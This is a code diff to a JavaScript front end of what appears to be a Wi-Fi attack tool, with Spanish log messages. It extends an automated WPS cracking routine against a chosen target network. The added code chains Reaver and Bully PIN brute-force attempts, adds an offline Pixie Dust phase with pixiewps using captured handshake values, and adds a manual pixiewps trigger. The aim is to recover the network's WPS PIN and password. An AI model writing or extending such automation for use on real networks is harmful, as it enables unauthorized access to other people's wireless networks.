@@ -4249,25 +4249,24 @@ window.simpleAttack = async function () {
         if (pinRaw && !manualPin) log('[WPS] PIN de mx-pin invalido (7 u 8 digitos); se ignora.', 'warn');
         const attempts = [];
         if (manualPin) {
-          attempts.push({ pin: manualPin, pixie: false, seconds: 120, label: `PIN manual ${manualPin}` });
-          attempts.push({ pin: manualPin, pixie: true, seconds: 90, label: `PIN manual ${manualPin} + Pixie` });
+          attempts.push({ tool: 'reaver', pin: manualPin, pixie: false, seconds: 120, label: `Reaver PIN manual ${manualPin}` });
+          attempts.push({ tool: 'reaver', pin: manualPin, pixie: true, seconds: 90, label: `Reaver PIN manual ${manualPin} + Pixie` });
+          attempts.push({ tool: 'bully', pin: manualPin, pixie: false, seconds: 120, label: `Bully PIN manual ${manualPin}` });
         } else {
-          attempts.push({ pin: null, pixie: true, seconds: 90, label: 'Pixie Dust' });
-          if (wpsMode) attempts.push({ pin: null, pixie: false, seconds: 60, label: 'PIN sin Pixie (2a pasada)' });
+          attempts.push({ tool: 'reaver', pin: null, pixie: true, seconds: 90, label: 'Reaver Pixie Dust' });
+          if (wpsMode) attempts.push({ tool: 'reaver', pin: null, pixie: false, seconds: 60, label: 'Reaver PIN sin Pixie (2a pasada)' });
+          attempts.push({ tool: 'bully', pin: null, pixie: false, seconds: 90, label: 'Bully online' });
         }
         let wpsGot = false;
         for (const at of attempts) {
           if (window._simpleStop || wpsGot) break;
-          log(`[WPS] (Linux) reaver ${at.label} contra ${ssid||bssid} CH${ch||'?'}…`, 'warn');
-          updateProgress && updateProgress(10, 'WPS Linux (reaver): ' + at.label + '…');
+          const toolLabel = at.tool === 'bully' ? 'bully' : 'reaver';
+          log(`[WPS] (Linux) ${toolLabel} ${at.label} contra ${ssid||bssid} CH${ch||'?'}…`, 'warn');
+          updateProgress && updateProgress(10, `WPS Linux (${toolLabel}): ${at.label}…`);
           try {
-            const wr = await window.__invoke('linux_reaver_auto', {
-              bssid,
-              channel: ch || 0,
-              pin: at.pin,
-              pixie: at.pixie,
-              seconds: at.seconds,
-            });
+            const wr = at.tool === 'bully'
+              ? await window.__invoke('linux_bully_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds })
+              : await window.__invoke('linux_reaver_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds });
             try { if (wr && wr.output) renderWpsResult(wr.output); } catch (e) { /* panel best-effort */ }
             if (wr && wr.pin) {
               const pinEl = $('mx-pin');
@@ -4287,7 +4286,40 @@ window.simpleAttack = async function () {
               log(`[WPS] Sin PIN/PSK (${at.label}): ` + (wr?.message || 'sin resultado'), 'warn');
             }
           } catch (e) {
-            log(`[WPS] reaver Linux fallo (${at.label}): ` + e, 'warn');
+            log(`[WPS] ${toolLabel} Linux fallo (${at.label}): ` + e, 'warn');
+          }
+        }
+        // Fase Pixie offline (pixiewps): solo si se capturaron valores PKE/PKR/etc. previamente.
+        if (!window._simpleStop && !wpsGot) {
+          const pke = valOrEmpty(window._pixiePke || '');
+          const pkr = valOrEmpty(window._pixiePkr || '');
+          const ehash1 = valOrEmpty(window._pixieEh1 || '');
+          const ehash2 = valOrEmpty(window._pixieEh2 || '');
+          const authkey = valOrEmpty(window._pixieAk || '');
+          const nonce = valOrEmpty(window._pixieNonce || '');
+          if (pke && pkr && ehash1 && ehash2 && authkey) {
+            log('[WPS] (Linux) pixiewps offline contra ' + (ssid||bssid) + ' CH' + (ch||'?') + '…', 'warn');
+            try {
+              const pr = await window.__invoke('linux_pixiewps', {
+                bssid, channel: ch || 0, pke, pkr, ehash1, ehash2, authkey,
+                e_nonce: nonce || null, seconds: 120
+              });
+              try { if (pr && pr.output) renderWpsResult(pr.output); } catch (e) {}
+              if (pr && pr.pin) {
+                const pinEl = $('mx-pin');
+                if (pinEl && !pinEl.value) pinEl.value = pr.pin;
+              }
+              if (pr && (pr.psk || pr.pin)) {
+                log('[WPS] ' + (pr.message || 'PIN obtenido por pixiewps'), 'ok');
+                wpsGot = true;
+              } else {
+                log('[WPS] pixiewps sin PIN: ' + (pr?.message || 'sin resultado'), 'warn');
+              }
+            } catch (e) {
+              log('[WPS] pixiewps Linux fallo: ' + e, 'warn');
+            }
+          } else {
+            log('[WPS] pixiewps saltado: no hay valores PKE/PKR/E-Hash/AuthKey capturados (captura M2/M4 primero).', 'info');
           }
         }
       } else if (autoMode) {
@@ -6562,6 +6594,28 @@ window.mxBullyPin = async function () {
   try {
     const r = await window.__invoke('linux_bully', { bssid: t.bssid, channel: t.channel || 0, pin, pixie: false, seconds: 120 });
     return await handleWpsToolResult(r, t, 'bully-pin');
+  } catch (e) { log('[WPS] ' + e, 'error'); return false; }
+  finally {
+    if (currentAttackId === atkId) currentAttackId = null;
+    showProgress(false);
+    setAttackRunning(false);
+  }
+};
+
+window.mxPixiewps = async function () {
+  const t = mxTarget();
+  if (!t.bssid) { log('Selecciona una red objetivo en Escanear.', 'warn'); return; }
+  const atkId = 'mx_pixiewps';
+  if (!claimAttack(atkId)) return false;
+  log(`[WPS] Pixiewps Linux (offline) contra ${t.ssid || t.bssid} CH${t.channel || '?'}. Necesita PKE/PKR/E-Hash1/E-Hash2/AuthKey capturados.`, 'warn');
+  showProgress(true); setAttackRunning(true, 'Pixiewps (Linux).');
+  try {
+    const r = await window.__invoke('linux_pixiewps', {
+      bssid: t.bssid, channel: t.channel || 0,
+      pke: null, pkr: null, ehash1: null, ehash2: null, authkey: null, e_nonce: null,
+      seconds: 120
+    });
+    return await handleWpsToolResult(r, t, 'pixiewps');
   } catch (e) { log('[WPS] ' + e, 'error'); return false; }
   finally {
     if (currentAttackId === atkId) currentAttackId = null;
